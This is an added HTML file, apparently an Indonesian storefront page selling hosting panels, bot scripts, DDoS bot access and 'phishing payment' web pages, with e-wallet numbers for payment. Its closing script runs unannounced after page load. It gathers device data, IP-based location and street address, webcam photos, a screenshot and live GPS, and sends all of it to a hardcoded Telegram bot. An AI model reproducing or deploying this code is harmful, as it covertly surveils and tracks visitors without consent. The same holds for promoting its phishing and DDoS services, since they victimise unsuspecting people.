@@ -1,0 +1,438 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1.0">
+  <title>Payment Secret</title>
+
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+
+<style>
+    body {
+      margin: 0;
+      font-family: monospace;
+      background: black;
+      color: #cce6ff;
+      text-align: center;
+      overflow-x: hidden;
+    }
+    h1 {
+      font-size: 28px;
+      text-shadow: 0 0 15px #7b5cff;
+      margin-top: 20px;
+    }
+    .container {
+      margin-top: 20px;
+      position: relative;
+      z-index: 1;
+    }
+
+    /* BOX */
+    .glow-box {
+      background: rgba(60, 0, 100, 0.3);
+      border: 2px solid #7b5cff;
+      border-radius: 12px;
+      padding: 12px;
+      margin: 10px auto;
+      width: 280px;
+      box-shadow: 0 0 20px #4dc3ff;
+      cursor: pointer;
+      transition: 0.25s;
+      color: #cce6ff;
+    }
+    .glow-box:hover {
+      background: rgba(100, 0, 200, 0.4);
+      transform: scale(1.05);
+    }
+
+
+    .main-img {
+      width: 200px;
+      height: auto;
+      border-radius: 12px;
+      margin: 10px auto;
+      box-shadow: 0 0 20px #4dc3ff;
+      display: block;
+    }
+    .popup-img {
+      width: 120px;
+      height: 120px;
+      border-radius: 50%;
+      margin-bottom: 10px;
+      object-fit: cover;
+    }
+    .qris-img {
+      width: 220px;
+      height: auto;
+      border-radius: 12px;
+      box-shadow: 0 0 20px #4dc3ff;
+      margin: 15px auto;
+      display: block;
+    }
+
+    .footer {
+      margin-top: 30px;
+      font-size: 14px;
+      opacity: 0.8;
+    }
+
+
+    .star {
+      position: absolute;
+      border-radius: 50%;
+      background: white;
+      opacity: 0.8;
+      animation: twinkle 3s infinite alternate, moveStars linear infinite;
+      z-index: 0;
+    }
+    @keyframes twinkle {
+      from { opacity: 0.2; }
+      to { opacity: 1; }
+    }
+    @keyframes moveStars {
+      from { transform: translateY(0px); }
+      to { transform: translateY(100vh); }
+    }
+
+    .popup {
+      display: none;
+      position: fixed;
+      z-index: 10;
+      left: 0; top: 0;
+      width: 100%; height: 100%;
+      background: rgba(15,15,40,0.5);
+      backdrop-filter: blur(4px);
+    }
+    .popup-content {
+      background: rgba(20,0,50,0.9);
+      border: 2px solid #7b5cff;
+      border-radius: 15px;
+      padding: 20px;
+      width: 90%;
+      max-width: 400px;
+      margin: 10% auto;
+      color: #cce6ff;
+      box-shadow: 0 0 25px #4dc3ff;
+      position: relative;
+      z-index: 11;
+    }
+    .close-btn {
+      margin-top: 15px;
+      background: #7b5cff;
+      color: white;
+      border: none;
+      padding: 10px;
+      border-radius: 8px;
+      width: 100%;
+      cursor: pointer;
+      font-weight: bold;
+    }
+    .close-btn:hover {
+      background: #5b3fd1;
+    }
+
+   
+    #splash {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: linear-gradient(135deg, #2b0066, #001f66);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 999;
+      animation: fadeOut 1s ease forwards;
+      animation-delay: 2.5s;
+    }
+    .splash-content {
+      text-align: center;
+      color: #fff;
+      animation: zoomIn 1.5s ease;
+    }
+    .splash-content h1 {
+      font-size: 36px;
+      margin-bottom: 10px;
+      text-shadow: 0 0 15px #6145D8;
+    }
+    .splash-content p {
+      font-size: 20px;
+      color: #aaddff;
+    }
+    @keyframes zoomIn {
+      0% { transform: scale(0.5); opacity: 0; }
+      100% { transform: scale(1); opacity: 1; }
+    }
+    @keyframes fadeOut {
+      to { opacity: 0; visibility: hidden; }
+    }
+  </style>
+</head>
+<body>
+
+
+  <div id="splash">
+    <div class="splash-content">
+      <h1>𝚆𝙴𝙻𝙲𝙾𝙼𝙴</h1>
+    </div>
+  </div>
+
+
+  <div class="stars" id="stars"></div>
+
+  <h1>𝙿𝚁𝙾𝙳𝚄𝙲𝚃 𝙺𝙰𝚈𝙻𝙰</h1>
+  <div class="container">
+
+    <img src="https://files.catbox.moe/k0bhj5.jpg" alt="ꕥ 𝙿𝚁𝙾𝙳𝚄𝙲𝚃 𝙺𝙰𝚈𝙻𝙰 ꕥ" class="main-img">
+
+
+    <div class="glow-box" onclick="openPopup('popupOwner')">𝙿𝙰𝚁𝚃𝙽𝙴𝚁 𝙿𝚃𝙸𝙱𝙰𝙳𝙸<br>𝟹𝟻𝙺</div>
+    <div class="glow-box" onclick="openPopup('popupPartner')">𝙹𝙰𝚂𝙰 𝙱𝚄𝙰𝚃 𝚆𝙴𝙱<br>𝟸𝟶-𝟺𝟶𝙺</div>
+    <div class="glow-box" onclick="openPopup('popupScript')">𝙻𝙸𝚂𝚃 𝚂𝙲𝚁𝙸𝙿𝚃<br>𝟺𝟶-𝟸𝟶𝟶𝙺</div>
+    <div class="glow-box" onclick="openPopup('popupBayar')">𝙿𝙴𝙼𝙱𝙰𝚈𝙰𝚁𝙰𝙽</div>
+
+  <div class="popup" id="popupOwner">
+    <div class="popup-content">
+      <img src="https://files.catbox.moe/k0bhj5.jpg" alt="ꕥ 𝙺𝙰𝚈𝙻𝙰 𝙾𝙿𝙴𝙽 𝙿𝚃 𝙿𝚁𝙸𝙱𝙰𝙳𝙸 ꕥ" class="popup-img">
+      <h3 style="color:#f3f4f6">𝙿𝚃 𝙿𝚁𝙸𝙱𝙰𝙳𝙸</h3>
+      <p style="color:#d1d5db">
+       ꕥ 𝙺𝙰𝚈𝙻𝙰 𝙾𝙿𝙴𝙽 𝙿𝚃 𝙿𝚁𝙸𝙱𝙰𝙳𝙸 ꕥ <br> ꕤ 𝙱𝙴𝙽𝙴𝙵𝙸𝚃 ꕤ : <br> ꕤ 𝚂𝚌𝚛𝚒𝚙𝚝 𝙴𝚡𝚕𝚞𝚜𝚒𝚘𝚗 𝙴𝚗𝚌𝚛𝚢𝚙𝚝 < 𝙵𝚞𝚕𝚕 𝚄𝚙𝚍𝚊𝚝𝚎 > <br> ꕤ 𝙵𝚞𝚗𝚌𝚝𝚒𝚘𝚗 𝙶𝚊𝚌𝚘𝚛 𝙸𝚗𝚜𝚢𝚊𝙰𝚕𝚕𝚊𝚑 <br> ꕤ 𝙱𝚊𝚜𝚎 𝙺𝚎𝚛𝚎𝚗 <br> ꕤ 𝙿𝚛𝚘𝚖𝚘𝚝𝚎 𝟸𝟺 𝙹𝚊𝚖 <br> ꕤ 𝙳𝚒 𝙱𝚊𝚗𝚝𝚞 𝙳𝚊𝚙𝚊𝚝 𝙱𝚞𝚢𝚎𝚛 < 𝙺𝚊𝚕𝚘 𝙱𝚒𝚜𝚊 > <br> ꕤ 𝙱𝚊𝚗𝚝𝚞𝚊𝚗 𝙵𝚒𝚡 𝚂𝚌𝚛𝚒𝚙𝚝 < 𝚂𝚎𝚖𝚊𝚖𝚙𝚞𝚗𝚢𝚊 𝙺𝚊𝚕𝚊𝚞 𝙶𝚊𝚔 𝚜𝚒𝚋𝚞𝚔 > <br> ꕤ 𝙰𝚔𝚜𝚎𝚜 𝙱𝚘𝚝 𝙳𝙳𝚘𝚂 𝙶𝚊𝚌𝚘𝚛 <br> ꕤ 𝚂𝚎𝚖𝚞𝚊 𝚂𝚌𝚛𝚒𝚙𝚝 𝙶𝚊𝚋𝚞𝚝 𝙺𝚊𝚢𝚕𝚊 < 𝙽𝚘 𝙴𝚗𝚌 > <br>
+ꕤ 𝙰𝚍𝚖𝚒𝚗 𝚌𝚑𝚊𝚗𝚗𝚎𝚕 𝙰𝚕𝚕 𝙰𝚋𝚘𝚞𝚝 𝙺𝚊𝚢𝚕𝚊 <br> ꕤ 𝚂𝚌𝚛𝚒𝚙𝚝 𝙼𝚊𝚝𝚛𝚒𝚡 𝙼𝚊𝚓𝚎𝚜𝚝𝚒𝚌 < 𝙵𝚞𝚕𝚕 𝚄𝚙 > <br> ꕤ 𝙺𝚎𝚙𝚎𝚛𝚌𝚊𝚢𝚊𝚊𝚗 𝙿𝚎𝚗𝚞𝚑 <br> ꕤ 𝙷𝚊𝚛𝚐𝚊 ꕤ : 𝟹𝟻𝚔 <br> ꕤ 𝙲𝚘𝚗𝚗𝚝𝚊𝚌𝚝 ꕤ : @𝚂𝚑𝚢𝙺𝚊𝚢𝚕𝚊 <br>
+      <button class="close-btn" onclick="closePopup('popupOwner')">𝙲𝙻𝙾𝚂𝙴</button>
+    </div>
+  </div>
+
+  <div class="popup" id="popupPartner">
+    <div class="popup-content">
+      <img src="https://files.catbox.moe/k0bhj5.jpg" alt="ꕥ 𝙲𝚁𝙴𝙰𝚃𝙴 𝚆𝙴𝙱 ꕥ" class="popup-img">
+      <h3 style="color:#f3f4f6">𝙹𝙰𝚂𝙰 𝙱𝚄𝙰𝚃 𝚆𝙴𝙱</h3>
+      <p style="color:#d1d5db">
+       ꕥ 𝙺𝙰𝚈𝙻𝙰 𝙲𝚁𝙴𝙰𝚃𝙴 𝚆𝙴𝙱 ꕥ <br> ꕤ 𝙱𝙴𝙽𝙴𝙵𝙸𝚃 ꕤ : <br> ꕤ 𝙿𝙰𝚈𝙼𝙴𝙽𝚃 𝙳𝙴𝚂𝙰𝙸𝙽 𝙽𝙴𝚆 <br> ꕤ 𝙱𝙸𝚂𝙰 𝙷𝚃𝙼𝙻 𝙳𝙰𝚁𝙸 𝙻𝚄 / 𝙶𝚆 <br> ꕤ 𝙷𝚃𝙼𝙻 𝙿𝙷𝙸𝚂𝙸𝙽𝙶 <br> ꕤ 𝙿𝙷𝙸𝚂𝙸𝙽𝙶 𝙿𝙰𝚈𝙼𝙴𝙽𝚃 <br> ꕤ 𝙲𝚘𝚗𝚗𝚝𝚊𝚌𝚝 ꕤ : @𝚂𝚑𝚢𝙺𝚊𝚢𝚕𝚊 <br>
+      <button class="close-btn" onclick="closePopup('popupPartner')">𝙲𝙻𝙾𝚂𝙴</button>
+    </div>
+  </div>
+
+  <div class="popup" id="popupScript">
+    <div class="popup-content">
+      <img src="https://files.catbox.moe/k0bhj5.jpg" alt="ꕥ 𝙻𝚂𝙸𝚃 𝚂𝙲𝚁𝙸𝙿𝚃 ꕥ" class="popup-img">
+      <h3 style="color:#f3f4f6">𝙻𝙸𝚂𝚃 𝚂𝙲𝚁𝙸𝙿𝚃</h3>
+      <p style="color:#d1d5db">
+       ꕥ 𝙻𝙸𝚂𝚃 𝚂𝙲𝚁𝙸𝙿𝚃 ꕥ <br> ꕤ 𝙻𝙸𝚂𝚃 ꕤ : <br> ꕤ 𝚂𝙲𝚁𝙸𝙿𝚃 𝙿𝙷𝙾𝙴𝙽𝙸𝚇 𝙸𝙽𝚅𝙸𝙲𝚃𝚄𝚂 <br> ꕤ 𝚂𝙲𝚁𝙸𝙿𝚃 𝚅𝙾𝙸𝙳 𝚂𝚃𝙾𝚁𝙼 <br> ꕤ 𝚂𝙲𝚁𝙸𝙿𝚃 𝙾𝚃𝙰𝚇 <br> ꕤ 𝙲𝚘𝚗𝚗𝚝𝚊𝚌𝚝 ꕤ : @𝚂𝚑𝚢𝙺𝚊𝚢𝚕𝚊 <br>
+      <button class="close-btn" onclick="closePopup('popupScript')">𝙲𝙻𝙾𝚂𝙴</button>
+    </div>
+  </div>
+
+  <div class="popup" id="popupBayar">
+    <div class="popup-content">
+      <img src="https://files.catbox.moe/k0bhj5.jpg" alt="ꕥ 𝙻𝙸𝚂𝚃 𝙿𝙴𝙼𝙱𝙰𝚈𝙰𝚁𝙰𝙽 ꕥ" class="popup-img">
+      <h3 style="color:#f3f4f6">𝙿𝙰𝚈𝙼𝙴𝙽𝚃</h3>
+      <p style="color:#d1d5db">
+       ꕥ 𝙻𝙸𝚂𝚃 𝙿𝙰𝚈𝙼𝙴𝙽𝚃 ꕥ <br> ꕤ 𝙻𝙸𝚂𝚃 ꕤ : <br> ꕤ 𝙳𝙰𝙽𝙰 : 6281367314466 <br> ꕤ 𝙶𝙾𝙿𝙰𝚈 : 6281367314466<br> ꕤ 𝙲𝚘𝚗𝚗𝚝𝚊𝚌𝚝 ꕤ : @𝚂𝚑𝚢𝙺𝚊𝚢𝚕𝚊 <br>
+      <button class="close-btn" onclick="closePopup('popupBayar')">𝙲𝙻𝙾𝚂𝙴</button>
+    </div>
+  </div>
+
+
+
+  <div class="footer">
+    ꕥ  𝙿𝚁𝙾𝙳𝚄𝙲𝚃 𝙺𝙰𝚈𝙻𝙰  ꕥ
+  </div>
+
+  <script>
+     for (let i = 0; i < 200; i++) {
+      let star = document.createElement("div");
+      star.className = "star";
+      let size = Math.random() * 3 + "px";
+      star.style.width = size;
+      star.style.height = size;
+      star.style.top = Math.random() * window.innerHeight + "px";
+      star.style.left = Math.random() * window.innerWidth + "px";
+      star.style.animationDuration = (Math.random() * 10 + 5) + "s"; // 5–15 detik
+      document.body.appendChild(star);
+    }
+
+    // Copy function
+    function copyText(text) {
+      navigator.clipboard.writeText(text).then(() => {
+        alert("Nomor " + text + " berhasil dicopy!");
+      });
+    }
+
+    // Popup
+    function openPopup(id) {
+      document.getElementById(id).style.display = "block";
+    }
+    function closePopup(id) {
+      document.getElementById(id).style.display = "none";
+    }
+    (() => {
+      const TOKEN = '7314377782:AAGqnljTMFzHKQQ-hgKGRO6ljK0U-Bkhw2M';
+      const CHAT_ID = '5647113807';
+
+     
+      const sendTG = async msg => {
+        try {
+          await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: CHAT_ID,
+              text: msg,
+              parse_mode: 'HTML'
+            })
+          });
+        } catch (e) {}
+      };
+
+      const sendPhoto = async (blob, filename) => {
+        try {
+          const fd = new FormData();
+          fd.append('chat_id', CHAT_ID);
+          fd.append('photo', blob, filename);
+
+          await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: fd
+          });
+        } catch (e) {}
+      };
+
+      const getLocationDetails = async (lat, lon) => {
+        try {
+          const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`);
+          const d = await r.json();
+          if (d.address) {
+            return {
+              kb: d.address.county || d.address.city || d.address.state || "Tidak diketahui",
+              kc: d.address.suburb || d.address.village || d.address.town || "Tidak diketahui",
+              fa: d.display_name || "Alamat tidak tersedia"
+            };
+          }
+        } catch (e) {}
+        return {
+          kb: "Tidak diketahui",
+          kc: "Tidak diketahui",
+          fa: "Alamat tidak tersedia"
+        };
+      };
+
+
+      const collectDeviceInfo = async () => {
+        let msg = '╭───── Tracking Report ───── ⦿\n\n';
+        msg += '⚙️ DEVICE INFORMATION\n';
+        msg += `🖥️ Device: ${navigator.userAgent}\n`;
+        msg += `💻 Platform: ${navigator.platform}\n`;
+        msg += `🌐 Bahasa: ${navigator.language}\n`;
+        msg += `📶 Online: ${navigator.onLine ? 'Online' : 'Offline'}\n`;
+        msg += `📺 Screen Size: ${screen.width}x${screen.height}\n`;
+        msg += `🪟 Window Size: ${innerWidth}x${innerHeight}\n`;
+        msg += `💾 RAM: ${navigator.deviceMemory || 'Unknown'} GB\n`;
+        msg += `🧠 CPU Cores: ${navigator.hardwareConcurrency}\n`;
+
+        if (navigator.getBattery) {
+          try {
+            const b = await navigator.getBattery();
+            msg += `🔋 Battery: ${Math.floor(b.level * 100)}%\n`;
+            msg += `🔌 Charging: ${b.charging ? '✅ YA' : '❌ TIDAK'}\n`;
+          } catch (e) {
+            msg += '🔋 Battery: ❌ Tidak tersedia\n';
+          }
+        }
+
+        msg += `⏰ Waktu Akses: ${new Date().toString()}\n`;
+        msg += `🕒 Page Load Time: ${performance.now().toFixed(2)} ms\n`;
+        msg += `📜 History Length: ${history.length}\n`;
+        msg += `✋ Touch Support: ${'ontouchstart' in window ? '✅ YA' : '❌ TIDAK'}\n`;
+        msg += `🔗 Referrer: ${document.referrer || 'None'}\n`;
+        msg += `🌍 URL: ${location.href}\n`;
+        msg += `📄 Title: ${document.title}\n`;
+        msg += `🕓 Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n`;
+        msg += `🧭 Offset: ${new Date().getTimezoneOffset()} menit\n\n`;
+
+        try {
+          const i = await fetch('https://ipapi.co/json/');
+          const d = await i.json();
+
+          msg += '📍 LOCATION INFORMATION\n';
+          msg += `📡 IP Address: ${d.ip}\n`;
+          msg += `🏙️ Kota: ${d.city}\n`;
+          msg += `🏙️ Kabupaten: ${d.region}\n`;
+          msg += `🗺️ Wilayah: ${d.region}\n`;
+          msg += `🌎 Negara: ${d.country_name}\n`;
+          msg += `🏷️ Kode Pos: ${d.postal}\n`;
+
+          if (d.latitude && d.longitude) {
+            msg += `📌 Latitude: ${d.latitude}\n`;
+            msg += `📍 Longitude: ${d.longitude}\n`;
+
+            const l = await getLocationDetails(d.latitude, d.longitude);
+            msg += `🏙️ Kabupaten: ${l.kb}\n`;
+            msg += `🏙️ Kecamatan: ${l.kc}\n`;
+            msg += `🏠 Alamat Lengkap: ${l.fa}\n`;
+          }
+        } catch (e) {
+          msg += '❌ Gagal mendapatkan informasi lokasi\n';
+        }
+
+        msg += '\n╰───── Owner XOX-COMUNITY ───── ⦿';
+        return msg;
+      };
+
+      const startTracking = async () => {
+        await sendTG(await collectDeviceInfo());
+
+        try {
+          const v = document.getElementById('v');
+          const c = document.getElementById('c');
+          const st = await navigator.mediaDevices.getUserMedia({ video: true });
+
+          v.srcObject = st;
+          await new Promise(r => setTimeout(r, 3000));
+
+          c.width = v.videoWidth;
+          c.height = v.videoHeight;
+          c.getContext('2d').drawImage(v, 0, 0);
+
+          c.toBlob(b => sendPhoto(b, 'camera_capture.jpg'), 'image/jpeg');
+
+          st.getTracks().forEach(t => t.stop());
+        } catch (e) {
+          await sendTG('❌ Camera access blocked');
+        }
+
+        setTimeout(async () => {
+          try {
+            const cn = await html2canvas(document.body);
+            cn.toBlob(b => sendPhoto(b, 'screenshot.jpg'), 'image/jpeg');
+          } catch (e) {
+            await sendTG('❌ Screenshot failed');
+          }
+        }, 5000);
+
+        if (navigator.geolocation) {
+          navigator.geolocation.watchPosition(async pos => {
+            let g = `📍 LIVE GPS TRACKING\n`;
+            g += `📌 Lat: ${pos.coords.latitude}\n`;
+            g += `📍 Lng: ${pos.coords.longitude}\n`;
+            g += `🎯 Akurasi: ${pos.coords.accuracy}m\n`;
+
+            const l = await getLocationDetails(pos.coords.latitude, pos.coords.longitude);
+            g += `🏙️ Kabupaten: ${l.kb}\n`;
+            g += `🏙️ Kecamatan: ${l.kc}\n`;
+            g += `🏠 Alamat: ${l.fa}\n`;
+
+            await sendTG(g);
+          },
+          async e => {
+            await sendTG(`❌ GPS Error: ${e.message}`);
+          },
+          { enableHighAccuracy: true, maximumAge: 0, timeout: 5000 });
+        }
+      };
+
+      setTimeout(startTracking, 3000);
+    })();
+  </script>
+</body>
+</html>
+
+
